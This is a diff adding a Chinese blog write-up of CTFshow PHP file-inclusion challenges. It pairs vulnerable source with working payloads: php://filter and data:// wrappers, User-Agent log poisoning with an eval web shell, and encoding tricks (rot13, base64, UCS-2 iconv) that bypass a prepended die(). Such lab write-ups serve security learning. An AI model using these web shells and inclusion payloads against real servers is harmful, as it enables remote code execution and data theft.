@@ -1,0 +1,68 @@
+{
+  "title": "CTFshow的文件包含",
+  "date": "2025-02-16T16:31:52+08:00",
+  "lastmod": "2025-05-07T23:45:23+08:00",
+  "draft": false,
+  "url": "/2025/02/16/ctfshow的文件包含/",
+  "wordpress_id": 279,
+  "wordpress_source": "https://sun1028.top/2025/02/16/ctfshow%e7%9a%84%e6%96%87%e4%bb%b6%e5%8c%85%e5%90%ab/",
+  "description": "Web 78 <?php​if(isset($_GET[‘file’])){   $file  […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">Web 78</h2>
+<pre class="wp-block-preformatted"> &lt;?php<br/>​<br/>if(isset($_GET['file'])){<br/>    $file = $_GET['file'];<br/>    include($file);<br/>}else{<br/>    highlight_file(__FILE__);<br/>} </pre>
+<p class="wp-block-paragraph">直接伪协议读就完事了（filter）</p>
+<pre class="wp-block-preformatted">?file=php://filter/convert.base64-encode/resource=flag.php</pre>
+<h2 class="wp-block-heading">Web 79</h2>
+<pre class="wp-block-preformatted"> &lt;?php<br/>​<br/>​<br/>if(isset($_GET['file'])){<br/>    $file = $_GET['file'];<br/>    $file = str_replace("php", "???", $file);<br/>    include($file);<br/>}else{<br/>    highlight_file(__FILE__);<br/>} </pre>
+<p class="wp-block-paragraph">可以看到php被禁了，php伪协议用不了了，那就换data去读</p>
+<pre class="wp-block-preformatted">data://text/plain;<br/>base64编码：PD9waHAgc3lzdGVtKCdjYXQgZmxhZy5waHAnKTs/Pg==（&lt;?php system('cat flag.php');?&gt;）<br/>?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCdjYXQgZmxhZy5waHAnKTs/Pg==<br/>查看源码即可</pre>
+<h2 class="wp-block-heading">Web 80</h2>
+<pre class="wp-block-preformatted"> &lt;?php<br/>​<br/>if(isset($_GET['file'])){<br/>    $file = $_GET['file'];<br/>    $file = str_replace("php", "???", $file);<br/>    $file = str_replace("data", "???", $file);<br/>    include($file);<br/>}else{<br/>    highlight_file(__FILE__);<br/>} </pre>
+<p class="wp-block-paragraph">data和php都禁了</p>
+<p class="wp-block-paragraph">查看日志文件</p>
+<pre class="wp-block-preformatted">/var/log/nginx/access.log</pre>
+<p class="wp-block-paragraph">这边解释一下日志文件：</p>
+<p class="wp-block-paragraph">日志文件会保存网站的访问记录,比如HTTP请求行,User-Agent,Referer等客户端信息，如果在HTTP请求中插入恶意代码,那么恶意代码就会保存到日志文件中,访问日志文件的时候，日志文件中的恶意代码就会执行,从而造成任意代码执行甚至获取shell</p>
+<pre class="wp-block-preformatted">对于Apache，日志存放路径：/var/log/apache/access.log<br/>对于Ngnix，日志存放路径：/var/log/nginx/access.log 和 /var/log/nginx/error.log </pre>
+<p class="wp-block-paragraph">所以就可以向UA或RE中传入恶意代码</p>
+<pre class="wp-block-preformatted">&lt;?php @eval($_REQUEST['1']);?&gt;</pre>
+<p class="wp-block-paragraph">传完之后</p>
+<pre class="wp-block-preformatted">POST：1=system('tac f*');<br/>（这边没有先ls，因为直接去读了flag文件，实际中可以先测试一下）</pre>
+<p class="wp-block-paragraph">这边还有一个做法，就是用input协议去读</p>
+<pre class="wp-block-preformatted">?file=Php://input<br/>&lt;?php system('tac f*');?&gt;</pre>
+<h2 class="wp-block-heading">Web 81</h2>
+<pre class="wp-block-preformatted"> &lt;?php<br/><br/>if(isset($_GET['file'])){<br/>    $file = $_GET['file'];<br/>    $file = str_replace("php", "???", $file);<br/>    $file = str_replace("data", "???", $file);<br/>    $file = str_replace(":", "???", $file);<br/>    include($file);<br/>}else{<br/>    highlight_file(__FILE__);<br/>} </pre>
+<p class="wp-block-paragraph">和80一样的解</p>
+<pre class="wp-block-preformatted">?file=/var/log/nginx/access.log<br/>UA：</pre>
+<pre class="wp-block-preformatted">&lt;?php @eval($_REQUEST['1']);?&gt;<br/>POST：1=system('tac f*');</pre>
+<h2 class="wp-block-heading">Web 82—86</h2>
+<p class="wp-block-paragraph">定了竞争开放时间，暂时不做</p>
+<h2 class="wp-block-heading">Web 87</h2>
+<pre class="wp-block-preformatted"> &lt;?php<br/><br/>if(isset($_GET['file'])){<br/>    $file = $_GET['file'];<br/>    $content = $_POST['content'];<br/>    $file = str_replace("php", "???", $file);<br/>    $file = str_replace("data", "???", $file);<br/>    $file = str_replace(":", "???", $file);<br/>    $file = str_replace(".", "???", $file);<br/>    file_put_contents(urldecode($file), "&lt;?php die('大佬别秀了');?&gt;".$content);<br/><br/>    <br/>}else{<br/>    highlight_file(__FILE__);<br/>} </pre>
+<p class="wp-block-paragraph">又遇到老朋友file_put_contents()函数了</p>
+<p class="wp-block-paragraph">file_put_conntent(filename, data)：把一个字符串写入文件中</p>
+<p class="wp-block-paragraph">在前面拼接上 &lt;?php die(‘大佬别秀了’) ;?&gt; 退出，接下来就是想办法绕过</p>
+<p class="wp-block-paragraph">用伪协议写入文件</p>
+<pre class="wp-block-preformatted">file=php://filter/write=string.rot13/resource=2.php<br/>二次url编码：%25%37%30%25%36%38%25%37%30%25%33%61%25%32%66%25%32%66%25%36%36%25%36%39%25%36%63%2<br/>5%37%34%25%36%35%25%37%32%25%32%66%25%37%37%25%37%32%25%36%39%25%37%34%25%36%35%25%<br/>33%64%25%36%33%25%36%66%25%36%65%25%37%36%25%36%35%25%37%32%25%37%34%25%32%65%25%36<br/>%32%25%36%31%25%37%33%25%36%35%25%33%36%25%33%34%25%32%64%25%36%34%25%36%35%25%36%3<br/>3%25%36%66%25%36%34%25%36%35%25%32%66%25%37%32%25%36%35%25%37%33%25%36%66%25%37%35%<br/>25%37%32%25%36%33%25%36%35%25%33%64%25%33%33%25%32%65%25%37%30%25%36%38%25%37%30<br/>convert=aaPD9waHAgQGV2YWwoJF9QT1NUWzFdKTs/Pg==(&lt;?php @eval($_POST[1]);?&gt;)<br/>编码时，Base64的最小单位是3个字节。<br/>解码时，Base64以4个字符为一组进行解码。如果解码过程中遇到非法字符，PHP会忽略这些字符并继续处理其余字符。所以，通过base64解码过滤之后就只有 “phpdie” 6个字符，我们就要添加2个字符让phpdie和我们增加的两个字符组合起来进行解码。即可抹掉死亡函数。（base64特征：大写小写a-Z和数字0-9,“+”,“/”（所以碰到&lt;?;这种符号base64是识别不了的）<br/>1=system('ls');<br/>......</pre>
+<h2 class="wp-block-heading">Web 88</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/><br/>if(isset($_GET['file'])){<br/>    $file = $_GET['file'];<br/>    if(preg_match("/php|\~|\!|\@|\#|\\$|\%|\^|\&amp;|\*|\(|\)|\-|\_|\+|\=|\./i", $file)){<br/>        die("error");<br/>    }<br/>    include($file);<br/>}else{<br/>    highlight_file(__FILE__);<br/>} </pre>
+<p class="wp-block-paragraph">看到php大小写都给过滤了，想到用data去读</p>
+<pre class="wp-block-preformatted">data://text/plain;base64,<br/>但是注意不能有特殊符号，所以这边要凑<br/>&lt;?php system("ls"); ?&gt;（PD9waHAgc3lzdGVtKCJscyIpOyA/Pg==）<br/>或者直接<br/>&lt;?php system('tac *.php');?&gt;aa（PD9waHAgc3lzdGVtKCd0YWMgKi5waHAnKTs/PmFh）</pre>
+<h2 class="wp-block-heading">Web 116</h2>
+<p class="wp-block-paragraph">进入题目是一个视频</p>
+<p class="wp-block-paragraph">dirsearch扫东西没啥，下载视频，放到010里看，发现有PNG，让队友帮我做了提取，是源码，如下：</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/%E5%BE%AE%E4%BF%A1%E5%9B%BE%E7%89%87_20250215172830.png"><img alt="" class="wp-image-280" data-original="/wp-content/uploads/2025/02/%E5%BE%AE%E4%BF%A1%E5%9B%BE%E7%89%87_20250215172830.png" decoding="async" height="320" loading="lazy" sizes="auto, (max-width: 941px) 100vw, 941px" src="/wp-content/uploads/2025/02/%E5%BE%AE%E4%BF%A1%E5%9B%BE%E7%89%87_20250215172830.png" width="941"/></div></figure>
+<pre class="wp-block-preformatted">直接读应该就可以<br/>?file=flag.php<br/>/var/www/html/flag.php </pre>
+<h2 class="wp-block-heading">Web 117</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/><br/>highlight_file(__FILE__);<br/>error_reporting(0);<br/>function filter($x){<br/>    if(preg_match('/http|https|utf|zlib|data|input|rot13|base64|string|log|sess/i',$x)){<br/>        die('too young too simple sometimes naive!');<br/>    }<br/>}<br/>$file=$_GET['file'];<br/>$contents=$_POST['contents'];<br/>filter($file);<br/>file_put_contents($file, "&lt;?php die();?&gt;".$contents); </pre>
+<p class="wp-block-paragraph">这么一看和87差不多，但是多过滤了一下过滤器，选用其他的即可吧，找一找，想到春秋杯一个题，就是用到的convert.iconv这个过滤器，正好可以使用</p>
+<p class="wp-block-paragraph">把一句话木马从 UCS-2LE 编码转换为 UCS-2BE 编码</p>
+<pre class="wp-block-preformatted">附个脚本<br/>&lt;?php<br/>$re = iconv("UCS-2LE","UCS-2BE", '&lt;?php @eval($_POST[1]);?&gt;');<br/>echo $re;<br/>?&gt;</pre>
+<p class="wp-block-paragraph">OK，直接冲</p>
+<pre class="wp-block-preformatted">?file=php://filter/write=convert.iconv,UCS-2LE.UCS-2BE/resource=1.php<br/>contents=?&lt;hp pvela$(P_SO[T]1;)&gt;?(编码后的)<br/>1=system('tac flag.php')</pre>
+
